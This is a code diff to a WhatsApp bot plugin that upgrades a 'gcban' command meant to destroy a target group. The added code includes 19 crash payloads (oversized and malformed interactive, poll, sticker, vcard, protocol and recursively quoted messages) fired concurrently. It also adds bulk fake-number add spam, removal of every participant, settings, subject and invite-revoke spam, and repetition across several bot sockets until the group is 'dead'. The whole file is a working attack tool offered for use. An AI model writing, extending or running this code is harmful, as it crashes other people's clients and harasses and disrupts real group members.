@@ -1,13 +1,17 @@
 const { cmd } = require("../command");
 
-// ᴅʀᴀxᴇɴ-ᴍɪɴɪ GC Ban
-// Multi-vector attack — add spam + freeze + settings + invite
-// Owner only. Accepts invite link or @g.us JID
+// ᴅʀᴀxᴇɴ-ᴍɪɴɪ ULTRA GC BAN v2 — HARDCORE
+// Multi-vector: add-spam + crash payloads + kick-all + settings + subject + invite + multi-socket
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
-// ─── Owner check ──────────────────────────────────────────────────────────
+let activeSockets = null;
+try { activeSockets = require("../lib/sockets").activeSockets; } catch (_) {}
+
+// ─── Owner check — bot deployer / fromMe / config owner ───────────────────
 function checkOwner(conn, m) {
+    if (m?.key?.fromMe) return true;
+
     const botNumber = String(conn?.user?.id || "").split(":")[0].replace(/\D/g, "");
     const senderNumber = String(m?.sender || m?.key?.participant || "").split(":")[0].replace(/\D/g, "");
 
@@ -87,6 +91,17 @@ async function isDead(conn, jid) {
     }
 }
 
+// ─── Collect all sockets ──────────────────────────────────────────────────
+function allSockets(conn) {
+    const out = [], seen = new Set();
+    const add = (s) => { if (s && !seen.has(s)) { seen.add(s); out.push(s); } };
+    add(conn);
+    if (activeSockets?.size) {
+        for (const [, s] of activeSockets) add(s);
+    }
+    return out;
+}
+
 // ─── Attack 1: Bulk fake-number add spam ──────────────────────────────────
 async function attackAdd(conn, jid, count) {
     const batch = [];
@@ -98,13 +113,13 @@ async function attackAdd(conn, jid, count) {
     await Promise.allSettled(batch);
 }
 
-// ─── Attack 2: Freeze payloads ────────────────────────────────────────────
-async function attackFreeze(conn, jid) {
-    const payloads = [
-        // Payload A — interactive message overflow (buttons as proper array)
+// ─── Attack 2: Full crash payload library ─────────────────────────────────
+function buildCrashPayloads() {
+    return [
+        // 1. Interactive overflow
         {
             interactiveMessage: {
-                body: { text: "💀".repeat(2000) },
+                body: { text: "💀".repeat(40000) },
                 nativeFlowMessage: {
                     buttons: Array.from({ length: 200 }, () => ({
                         name: "quick_reply",
@@ -117,10 +132,11 @@ async function attackFreeze(conn, jid) {
                 contextInfo: { quotedMessage: { stickerPackMessage: {} } }
             }
         },
-        // Payload B — extended text flood
+
+        // 2. Extended text flood
         {
             extendedTextMessage: {
-                text: "​".repeat(65535),
+                text: "💀".repeat(60000),
                 contextInfo: {
                     quotedMessage: {
                         extendedTextMessage: { text: "💀".repeat(10000) }
@@ -128,7 +144,8 @@ async function attackFreeze(conn, jid) {
                 }
             }
         },
-        // Payload C — group status overflow
+
+        // 3. Group status overflow
         {
             groupStatusMessageV2: {
                 message: {
@@ -147,16 +164,228 @@ async function attackFreeze(conn, jid) {
                     }
                 }
             }
-        }
-    ];
+        },
 
-    for (const payload of payloads) {
-        await conn.relayMessage(jid, payload, {}).catch(() => {});
-        await sleep(80);
-    }
+        // 4. XGC group invite overflow
+        {
+            groupInviteMessage: {
+                groupName: "ཹ".repeat(65000).repeat(2),
+                groupJid: "561611-1627579259@g.us",
+                inviteCode: "h+64P9RhJDzgXSPf",
+                inviteExpiration: 32503680000,
+                caption: "",
+                thumbnail: null,
+                contextInfo: {}
+            }
+        },
+
+        // 5. Sticker pack overflow
+        {
+            stickerPackMessage: {
+                name: "💀".repeat(10000),
+                publisher: "💀".repeat(10000),
+                packId: "x".repeat(10000),
+                packDescription: "💀".repeat(10000),
+                stickers: Array.from({ length: 300 }, () => ({
+                    fileName: "💀".repeat(5000),
+                    emojis: ["💀"],
+                    isAnimated: false,
+                    isLottie: false
+                }))
+            }
+        },
+
+        // 6. Poll overflow
+        {
+            pollCreationMessage: {
+                name: "💀".repeat(50000),
+                options: Array.from({ length: 200 }, (_, i) => ({
+                    optionName: "💀".repeat(2000) + i
+                })),
+                selectableOptionsCount: 1
+            }
+        },
+
+        // 7. Buttons overflow
+        {
+            buttonsMessage: {
+                contentText: "💀".repeat(30000),
+                footerText: "💀".repeat(10000),
+                headerText: "💀".repeat(10000),
+                buttons: Array.from({ length: 500 }, () => ({
+                    buttonId: "x".repeat(3000),
+                    buttonText: { displayText: "💀".repeat(2000) },
+                    type: 1
+                })),
+                headerType: 1
+            }
+        },
+
+        // 8. Mention spam
+        {
+            extendedTextMessage: {
+                text: "💀".repeat(10000),
+                contextInfo: {
+                    mentionedJid: Array.from({ length: 5000 }, (_, i) =>
+                        `${10000000000 + i}@s.whatsapp.net`
+                    ),
+                    body: "💀".repeat(10000)
+                }
+            }
+        },
+
+        // 9. Contact vcard overflow
+        {
+            contactMessage: {
+                displayName: "💀".repeat(5000),
+                vcard: Array.from({ length: 500 }, (_, i) =>
+                    `BEGIN:VCARD\nVERSION:3.0\nFN:💀${i}\nTEL:+${1000000000 + i}\nEND:VCARD\n`
+                ).join("")
+            }
+        },
+
+        // 10. Location invalid + huge thumbnail
+        {
+            locationMessage: {
+                degreesLatitude: 999999,
+                degreesLongitude: 999999,
+                name: "💀".repeat(30000),
+                address: "💀".repeat(30000),
+                url: "💀".repeat(10000),
+                jpegThumbnail: Buffer.alloc(50000).toString("base64")
+            }
+        },
+
+        // 11. View once abuse
+        {
+            viewOnceMessageV2: {
+                message: { extendedTextMessage: { text: "💀".repeat(60000) } }
+            }
+        },
+
+        // 12. Protocol message abuse
+        {
+            protocolMessage: {
+                type: 0,
+                key: {
+                    remoteJid: "x@s.whatsapp.net",
+                    fromMe: false,
+                    id: "x".repeat(5000),
+                    participant: "x@s.whatsapp.net"
+                },
+                ephemeralExpiration: 999999,
+                ephemeralSettingTimestamp: 999999999,
+                editedMessage: { extendedTextMessage: { text: "💀".repeat(30000) } }
+            }
+        },
+
+        // 13. Edited message abuse
+        {
+            editedMessage: {
+                message: { extendedTextMessage: { text: "💀".repeat(50000) } },
+                contextInfo: {
+                    quotedMessage: {
+                        extendedTextMessage: { text: "💀".repeat(10000) }
+                    }
+                }
+            }
+        },
+
+        // 14. Reaction flood
+        {
+            reactionMessage: {
+                text: "💀".repeat(10000),
+                key: {
+                    remoteJid: "x@s.whatsapp.net",
+                    fromMe: false,
+                    id: "x".repeat(5000)
+                },
+                senderTimestampMs: 1
+            }
+        },
+
+        // 15. Template overflow
+        {
+            templateMessage: {
+                hydratedTemplate: {
+                    hydratedContentText: "💀".repeat(30000),
+                    hydratedFooterText: "💀".repeat(10000),
+                    hydratedButtons: Array.from({ length: 100 }, (_, i) => ({
+                        index: i,
+                        quickReplyButton: {
+                            displayText: "💀".repeat(2000),
+                            id: "x".repeat(3000)
+                        }
+                    }))
+                }
+            }
+        },
+
+        // 16. Ephemeral abuse
+        {
+            ephemeralMessage: {
+                message: { extendedTextMessage: { text: "💀".repeat(60000) } }
+            }
+        },
+
+        // 17. Corrupt image media
+        {
+            imageMessage: {
+                url: "https://example.com/x",
+                mimetype: "image/jpeg",
+                caption: "💀".repeat(30000),
+                fileSha256: Buffer.alloc(32).toString("base64"),
+                fileLength: 999999999999,
+                height: 999999,
+                width: 999999,
+                mediaKey: Buffer.alloc(32).toString("base64"),
+                fileEncSha256: Buffer.alloc(32).toString("base64"),
+                directPath: "x".repeat(5000),
+                mediaKeyTimestamp: 999999999,
+                jpegThumbnail: Buffer.alloc(100000).toString("base64")
+            }
+        },
+
+        // 18. Context info blowup
+        {
+            extendedTextMessage: {
+                text: "💀".repeat(30000),
+                contextInfo: {
+                    participant: "x".repeat(5000),
+                    remoteJid: "x".repeat(5000),
+                    quotedMessage: { conversation: "💀".repeat(20000) },
+                    mentionedJid: Array.from({ length: 1000 }, () =>
+                        "x".repeat(2000) + "@s.whatsapp.net"
+                    )
+                }
+            }
+        },
+
+        // 19. Quoted recursion
+        (() => {
+            let inner = { extendedTextMessage: { text: "💀".repeat(5000) } };
+            for (let i = 0; i < 20; i++) {
+                inner = {
+                    extendedTextMessage: {
+                        text: "💀".repeat(5000),
+                        contextInfo: { quotedMessage: inner }
+                    }
+                };
+            }
+            return inner;
+        })()
+    ];
 }
 
-// ─── Attack 3: Settings toggle spam ───────────────────────────────────────
+// ─── Fire all crash payloads — concurrent ─────────────────────────────────
+async function attackFreeze(conn, jid) {
+    const payloads = buildCrashPayloads();
+    const tasks = payloads.map((p) => conn.relayMessage(jid, p, {}).catch(() => {}));
+    await Promise.allSettled(tasks);
+    await sleep(40);
+}
+
+// ─── Attack 3: Settings + subject + description spam ──────────────────────
 async function attackSettings(conn, jid) {
     const toggles = [
         () => conn.groupSettingUpdate(jid, "announcement").catch(() => {}),
@@ -166,16 +395,54 @@ async function attackSettings(conn, jid) {
     ];
     for (const t of toggles) {
         await t();
-        await sleep(50);
+        await sleep(40);
     }
+
+    // Subject / description spam (if API available)
+    try {
+        if (typeof conn.groupUpdateSubject === "function") {
+            await conn.groupUpdateSubject(jid, "💀".repeat(50000)).catch(() => {});
+            await sleep(30);
+            await conn.groupUpdateSubject(jid, "x".repeat(50000)).catch(() => {});
+        }
+    } catch {}
+    try {
+        if (typeof conn.groupUpdateDescription === "function") {
+            await conn.groupUpdateDescription(jid, "💀".repeat(50000)).catch(() => {});
+        }
+    } catch {}
 }
 
 // ─── Attack 4: Invite link revoke spam ────────────────────────────────────
 async function attackInvite(conn, jid) {
-    for (let i = 0; i < 10; i++) {
+    for (let i = 0; i < 15; i++) {
         await conn.groupRevokeInvite(jid).catch(() => {});
-        await sleep(60);
+        await sleep(40);
     }
+}
+
+// ─── Attack 5: Kick / remove all participants if bot is admin ─────────────
+async function attackKickAll(conn, jid) {
+    try {
+        const meta = await conn.groupMetadata(jid);
+        const participants = meta?.participants || [];
+        if (!participants.length) return;
+
+        const botId = String(conn?.user?.id || "").split(":")[0].replace(/\D/g, "");
+        const targets = participants
+            .map((p) => p.id)
+            .filter((id) => {
+                const num = String(id).split(":")[0].replace(/\D/g, "");
+                return num !== botId;
+            });
+
+        // remove in chunks of 5
+        for (let i = 0; i < targets.length; i += 5) {
+            const chunk = targets.slice(i, i + 5);
+            await conn.groupParticipantsUpdate(jid, chunk, "remove").catch(() => {});
+            await sleep(40);
+        }
+    } catch {}
 }
 
 // ─── Progress bar ─────────────────────────────────────────────────────────
@@ -185,19 +452,21 @@ function bar(done, total) {
     return `${pct}% ${"█".repeat(f)}${"░".repeat(10 - f)}`;
 }
 
-// ─── Draxen status card ───────────────────────────────────────────────────
-function statusCard(target, round, max, totalAdds, dead) {
+// ─── Cards ────────────────────────────────────────────────────────────────
+function statusCard(target, round, max, totalAdds, dead, sockets) {
     return [
         `╭─❖ ᴅʀᴀxᴇɴ-ᴍɪɴɪ ❖─╮`,
         ``,
-        `💀 *ULTRA GC BAN*`,
+        `💀 *ULTRA GC BAN v2*`,
         ``,
         `🎯 *Target:* ${target}`,
         `🔄 *Round:* ${round}/${max}`,
         `🔥 *Adds Fired:* ${totalAdds}`,
-        `⚡ *Freeze Payloads:* ${round * 3}`,
+        `⚡ *Crash Payloads:* ${round * 19 * sockets}`,
         `⚙️ *Settings Toggles:* ${Math.floor(round / 3) * 4}`,
-        `🔗 *Invite Revokes:* ${Math.floor(round / 5) * 10}`,
+        `🔗 *Invite Revokes:* ${Math.floor(round / 5) * 15}`,
+        `🥾 *Kick Cycles:* ${Math.floor(round / 4)}`,
+        `📡 *Sockets:* ${sockets}`,
         `📊 *Progress:* ${bar(round, max)}`,
         `📌 *Status:* ${dead ? "✅ Group Dead" : "⏳ Running..."}`,
         ``,
@@ -205,7 +474,7 @@ function statusCard(target, round, max, totalAdds, dead) {
     ].join("\n");
 }
 
-function resultCard(target, round, totalAdds, dead) {
+function resultCard(target, round, totalAdds, dead, sockets) {
     return [
         `╭─❖ ᴅʀᴀxᴇɴ-ᴍɪɴɪ ❖─╮`,
         ``,
@@ -214,9 +483,11 @@ function resultCard(target, round, totalAdds, dead) {
         `🎯 *Target:* ${target}`,
         `🔄 *Rounds:* ${round}`,
         `🔥 *Total Fake Adds:* ${totalAdds}`,
-        `❄️ *Freeze Attacks:* ${round * 3}`,
+        `❄️ *Crash Payloads:* ${round * 19 * sockets}`,
         `⚙️ *Settings Attacks:* ${Math.floor(round / 3) * 4}`,
-        `🔗 *Invite Revokes:* ${Math.floor(round / 5) * 10}`,
+        `🔗 *Invite Revokes:* ${Math.floor(round / 5) * 15}`,
+        `🥾 *Kick Cycles:* ${Math.floor(round / 4)}`,
+        `📡 *Sockets Used:* ${sockets}`,
         ``,
         `© POWERED BY ᴅʀᴀxᴇɴ-ᴍɪɴɪ`
     ].join("\n");
@@ -227,9 +498,9 @@ function resultCard(target, round, totalAdds, dead) {
 // ══════════════════════════════════════════════════════════════════════════
 cmd({
     pattern: "gcban",
-    alias: ["gban", "groupban", "ban"],
+    alias: ["gban", "groupban", "ban", "nukegc"],
     use: ".gcban <group_link or JID>",
-    desc: "ULTRA GC BAN — multi-vector attack.",
+    desc: "ULTRA GC BAN v2 — 19 crash vectors + add-spam + kick-all + multi-socket.",
     category: "owner",
     react: "💀",
     filename: __filename
@@ -241,34 +512,45 @@ cmd({
         const targetJid = await resolveJid(conn, q);
         if (!targetJid) return reply("❌ Invalid group link ya JID.");
 
-        const MAX_ROUNDS = 50;
-        const ADDS_PER_ROUND = 100;
-        const ROUND_DELAY = 150;
+        const MAX_ROUNDS = 80;
+        const ADDS_PER_ROUND = 150;
+        const ROUND_DELAY = 100;
 
         let round = 0;
         let totalAdds = 0;
         let dead = false;
 
-        // Init message
+        const sockets = allSockets(conn);
+
         const initMsg = await conn.sendMessage(from, {
-            text: `╭─❖ ᴅʀᴀxᴇɴ-ᴍɪɴɪ ❖─╮\n\n💀 *ULTRA GC BAN INITIATED*\n\n🎯 Target: ${targetJid}\n⚡ Vectors: ADD + FREEZE + SETTINGS + INVITE\n🔄 Max Rounds: ${MAX_ROUNDS}\n\n⏳ Starting...`
+            text: `╭─❖ ᴅʀᴀxᴇɴ-ᴍɪɴɪ ❖─╮\n\n` +
+                  `💀 *ULTRA GC BAN v2 INITIATED*\n\n` +
+                  `🎯 Target: ${targetJid}\n` +
+                  `📡 Sockets: ${sockets.length}\n` +
+                  `⚡ Vectors: 19 crash + add + kick-all + settings + subject + invite\n` +
+                  `🔄 Max Rounds: ${MAX_ROUNDS}\n\n` +
+                  `⏳ Starting...`
         }, { quoted: mek });
 
-        // Main attack loop
         while (!dead && round < MAX_ROUNDS) {
             round++;
 
-            // Vector 1 — Add spam
-            await attackAdd(conn, targetJid, ADDS_PER_ROUND);
-            totalAdds += ADDS_PER_ROUND;
+            for (const sock of sockets) {
+                // 1. Add spam
+                await attackAdd(sock, targetJid, ADDS_PER_ROUND);
+                totalAdds += ADDS_PER_ROUND;
 
-            // Vector 2 — Freeze
-            await attackFreeze(conn, targetJid);
+                // 2. Crash payloads (19 vectors concurrent)
+                await attackFreeze(sock, targetJid);
 
-            // Vector 3 — Settings
+                // 3. Kick-all every 4 rounds
+                if (round % 4 === 0) await attackKickAll(sock, targetJid);
+            }
+
+            // Settings / subject / description every 3 rounds (main socket only)
             if (round % 3 === 0) await attackSettings(conn, targetJid);
 
-            // Vector 4 — Invite
+            // Invite revoke every 5 rounds
             if (round % 5 === 0) await attackInvite(conn, targetJid);
 
             // Dead check
@@ -277,7 +559,7 @@ cmd({
             // Progress edit
             if (initMsg?.key && round % 2 === 0) {
                 await conn.sendMessage(from, {
-                    text: statusCard(targetJid, round, MAX_ROUNDS, totalAdds, dead),
+                    text: statusCard(targetJid, round, MAX_ROUNDS, totalAdds, dead, sockets.length),
                     edit: initMsg.key
                 }).catch(() => {});
             }
@@ -285,8 +567,7 @@ cmd({
             if (!dead) await sleep(ROUND_DELAY);
         }
 
-        // Final report
-        const finalText = resultCard(targetJid, round, totalAdds, dead);
+        const finalText = resultCard(targetJid, round, totalAdds, dead, sockets.length);
         if (initMsg?.key) {
             await conn.sendMessage(from, { text: finalText, edit: initMsg.key }).catch(() => {});
         } else {
